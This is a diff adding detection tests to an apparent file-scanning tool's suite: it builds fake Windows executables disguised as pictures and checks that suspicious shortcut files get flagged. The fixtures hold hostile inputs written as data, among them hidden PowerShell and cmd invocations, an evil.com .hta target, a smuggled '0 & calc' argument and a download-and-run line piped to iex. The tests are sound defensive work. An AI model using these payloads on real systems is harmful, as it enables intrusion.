@@ -43,6 +43,26 @@ const TF = require("../../factory/electron/shield-rules.js"); // TechFix's shiel
     for (const [nm, b] of [["a.com", eicar], ["a.zip", zip([["x/a.com", eicar]])], ["b.zip", zip([["in.zip", zip([["a.com", eicar]])]])]]) { const r = await E.inspect(nm, b, { sha256 }); assert(r.certain && r.level === "danger", nm); }
   });
   await t("EICAR text quoted inside a longer document is not detected", async () => assert(!(await E.inspect("doc.txt", Buffer.concat([Buffer.from("see "), eicar]), { sha256, sig })).certain));
+  await t("SHA-256 written in the rules gives the standard result", async () => { for (const n of [0, 1, 55, 56, 63, 64, 65, 119, 120, 1000, 32768]) { const b = crypto.randomBytes(n); assert.strictEqual(R.sha256(b), await sha256(b), String(n)); } });
+  await t("a program under a picture's name: only an exact, empty icon holder is left alone", async () => {
+    // Built here with made-up code: the real one belongs to its maker. Same shape, its own fingerprints.
+    const ask = '<assembly xmlns="urn:schemas-microsoft-com:asm.v1" manifestVersion="1.0"></assembly>', run = crypto.randomBytes(32768);
+    const make = (o) => {
+      o = o || {}; const h = Buffer.alloc(4096), rs = Buffer.alloc(4096), pe = 200, op = pe + 24; h.write("MZ"); h.writeUInt32LE(pe, 60); h.write("PE", pe); h.writeUInt16LE(0x14c, pe + 4); h.writeUInt16LE(4, pe + 6); h.writeUInt16LE(224, pe + 20); h.writeUInt16LE(0x10f, pe + 22);
+      h.writeUInt16LE(0x10b, op); for (const [k, v] of [[16, o.entry || 0x1005], [28, 0x400000], [32, 4096], [36, 4096], [92, 16], [104, 0x5434], [112, 36864], [192, 0x5000], [168, o.tls || 0]]) h.writeUInt32LE(v, op + k);
+      [[4096, 16384, 0x60000020], [20480, 4096, 0x40000040], [24576, 12288, 0xc0000040], [36864, 4096, o.flags || 0x40000040]].forEach((s, i) => { const p = op + 224 + i * 40; h.writeUInt32LE(s[0], p + 12); h.writeUInt32LE(s[1], p + 16); h.writeUInt32LE(s[0], p + 20); h.writeUInt32LE(s[2], p + 36); });
+      const items = o.items || [[3, Buffer.concat([Buffer.from([0x89, 0x50, 0x4e, 0x47]), Buffer.alloc(40)])], [24, Buffer.from(ask)]]; rs.writeUInt16LE(items.length, 14); let at = 1024;
+      items.forEach(([type, d], i) => { const a = 100 + i * 100, b = a + 24, c = b + 24; rs.writeUInt32LE(type, 16 + i * 8); rs.writeUInt32LE((0x80000000 | a) >>> 0, 20 + i * 8); rs.writeUInt16LE(1, a + 14); rs.writeUInt32LE((0x80000000 | b) >>> 0, a + 20); rs.writeUInt16LE(1, b + 14); rs.writeUInt32LE(c, b + 20); rs.writeUInt32LE(36864 + at, c); rs.writeUInt32LE(d.length, c + 4); d.copy(rs, at); at += d.length + 8; });
+      const f = Buffer.concat([h, o.run || run, rs, o.after || Buffer.alloc(0)]); return f;
+    };
+    const code = await sha256(run), asks = await sha256(Buffer.from(ask)), png = Buffer.concat([Buffer.from([0x89, 0x50, 0x4e, 0x47]), Buffer.alloc(40)]), other = Buffer.from(run); other[5000] ^= 1;
+    for (const h of [R.iconHolder, TF._test.iconHolder]) {
+      const ok = (b) => h(b, code, asks); assert(ok(make())); assert.strictEqual(h(make()), false, "unknown code is never cleared");
+      for (const [why, o] of Object.entries({ "one byte of code changed": { run: other }, "another entry point": { entry: 0x1000 }, "start-up callback": { tls: 0x6000 }, "icons that could run": { flags: 0x60000020 }, "something added at the end": { after: Buffer.alloc(512) }, "a program among the icons": { items: [[3, Buffer.concat([Buffer.from("MZ"), Buffer.alloc(60)])]] }, "raw data": { items: [[3, png], [10, Buffer.alloc(50)]] }, "another manifest": { items: [[3, png], [24, Buffer.from(ask.replace("1.0", "1.1"))]] }, "no icon": { items: [[24, Buffer.from(ask)]] } })) assert.strictEqual(ok(make(o)), false, why);
+      const good = make(); for (let i = 0; i < 1500; i++) { const b = Buffer.from(good); b[4096 + crypto.randomInt(32768)] ^= 1 + crypto.randomInt(255); assert.strictEqual(ok(b), false); ok(good.subarray(0, crypto.randomInt(good.length))); }
+    }
+    assert(/disguised/.test(codes(await E.inspect("photo.png", make(), {})).join())); assert(/disguised/.test(TF.scanFile("photo.png", make()).findings.map((f) => f.code).join()), "the folder and the name prove nothing");
+  });
   await t("signature list: every stored prefix is found, others are not", async () => {
     assert(sig.count > 50000);
     const raw = fs.readFileSync(path.join(__dirname, "../sig/signatures.bin"));
@@ -92,6 +112,8 @@ const TF = require("../../factory/electron/shield-rules.js"); // TechFix's shiel
     for (const o of [{ web: "https://evil.com/facture.hta" }, { web: "https://evil.com/a%2Ejs" }, { base: "C:\\Windows\\System32\\cmd" }, { rel: "cmd" }]) assert(/fakeShortcut/.test(await look("facture.pdf.lnk", o)), JSON.stringify(o));
     const PS = "C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe";
     for (const o of [{ base: PS, args: "-w hidden -c calc" }, { item: "powershell.exe" }, { env: "%SystemRoot%\\System32\\cmd.exe", args: "/c start x" }, { rel: "..\\..\\mshta.exe" }, { base: T + "facture.pdf", env: PS }, { base: T + "facture.pdf", item: "cmd.exe" }, { base: "E:\\hidden\\payload.js" }, { base: "E:\\payload.scr" }, { base: PS + "." }, { base: T + "facture.pdf", args: "/c something" }]) assert(/fakeShortcut/.test(await look("facture.pdf.lnk", o)), JSON.stringify(o));
+    for (const n of ["0", "14", "302"]) assert.strictEqual(await look("Questionnaire.docx.lnk", { base: T + "Questionnaire.docx", item: "Questionnaire.docx", args: n }), "", "Word's recovery shortcut, " + n);
+    for (const o of [{ base: T + "a.docx", args: "0 & calc" }, { base: T + "a.docx", args: "/m" }, { base: T + "a.docx", args: "12345" }, { base: "E:\\payload.js", args: "0" }, { base: PS, args: "0" }, { args: "0" }]) assert(/fakeShortcut/.test(await look("Questionnaire.docx.lnk", o)), JSON.stringify(o));
     assert(/doubleExt/.test(codes(await E.inspect("facture.pdf.lnk", Buffer.from("MZ not a shortcut"), {})).join()));
     assert.strictEqual(await look("Chrome.lnk", { base: "C:\\Program Files\\Google\\Chrome\\Application\\chrome.exe" }), ""); assert.strictEqual(await look("Setup.lnk", { base: "E:\\setup.exe" }), "shortcut");
     assert(/sMalicious/.test(await look("Notes.lnk", { base: PS, args: "-w hidden -enc " + "QUFB".repeat(30) + "; iwr http://203.0.113.9/a | iex" })));
